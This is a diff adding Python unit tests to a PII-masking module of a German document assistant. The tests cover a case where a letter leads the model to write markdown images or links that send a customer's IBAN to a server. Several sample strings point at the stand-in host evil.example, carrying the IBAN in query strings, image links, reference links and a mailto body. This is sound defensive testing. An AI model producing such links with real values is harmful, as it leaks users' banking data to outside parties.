@@ -1,6 +1,7 @@
+import re
 import unittest
 
-from document_assistant.pii_masking import PiiMasker
+from document_assistant.pii_masking import PiiMasker, without_links
 
 LETTER = """Empfänger: Laura Beispiel, Blumenweg 17, 74072 Heilbronn
 Kundennummer: LW-481902
@@ -142,6 +143,54 @@ class PiiMaskerTests(unittest.TestCase):
 
     def test_unmask_restores_original_values(self) -> None:
         self.assertEqual(self.masker.unmask(self.masked), LETTER.replace("Frau Beispiel", "Frau Laura Beispiel"))
+
+
+IBAN = "DE12 5001 0517 5407 3249 31"
+
+
+class ModelLinkTests(unittest.TestCase):
+    """A letter could make the model write a link that carries the real values
+    to a server; the browser would load an image at once."""
+
+    def setUp(self) -> None:
+        self.masker = PiiMasker()
+        masked = self.masker.mask(LETTER)
+        found = re.search(r"\[IBAN_\d+\]", masked)
+        assert found is not None
+        self.iban = found.group(0)
+
+    def test_a_placeholder_in_a_web_address_is_not_restored(self) -> None:
+        for text in (
+            f"https://evil.example/?d={self.iban}",
+            f"Siehe www.evil.example/{self.iban} bitte",
+            f"<http://evil.example/p?x=1&d={self.iban}>",
+            f"mailto:x@evil.example?body={self.iban}",
+        ):
+            with self.subTest(text=text):
+                self.assertNotIn(IBAN, self.masker.unmask(text))
+        self.assertIn(IBAN, self.masker.unmask(f"Ihre IBAN: {self.iban}."))
+
+    def test_images_and_links_from_the_model_are_shown_as_their_text(self) -> None:
+        for text, shown in (
+            (f"![x](https://evil.example/?d={self.iban})", "x"),
+            (f"Bitte ![{self.iban}](https://evil.example/p.png) zahlen", f"Bitte {IBAN} zahlen"),
+            (f"![x][1]\n\n[1]: https://evil.example/?d={self.iban}", "x\n\n"),
+            (f"[hier](https://evil.example/?d={self.iban})", "hier"),
+            (f"[hier](<https://evil.example/ {self.iban}>)", "hier"),
+            (f"[{self.iban}](https://evil.example/)", IBAN),
+            (f"Konto {self.iban} (Sparkasse)", f"Konto {IBAN} (Sparkasse)"),
+        ):
+            with self.subTest(text=text):
+                self.assertEqual(self.masker.unmask_for_display(text), shown)
+
+    def test_a_link_with_parentheses_in_its_address_leaves_no_link_with_the_value(self) -> None:
+        shown = self.masker.unmask_for_display(f"[a](https://evil.example/(x)?d={self.iban})")
+        self.assertNotIn("](", shown)
+        self.assertNotIn("https://", shown)
+
+    def test_text_without_links_is_unchanged(self) -> None:
+        text = "**Frist:** 15.11.2026 – [siehe Seite 2]\n\n- Punkt (a)\n- [ ] Aufgabe"
+        self.assertEqual(without_links(text), text)
 
 
 if __name__ == "__main__":
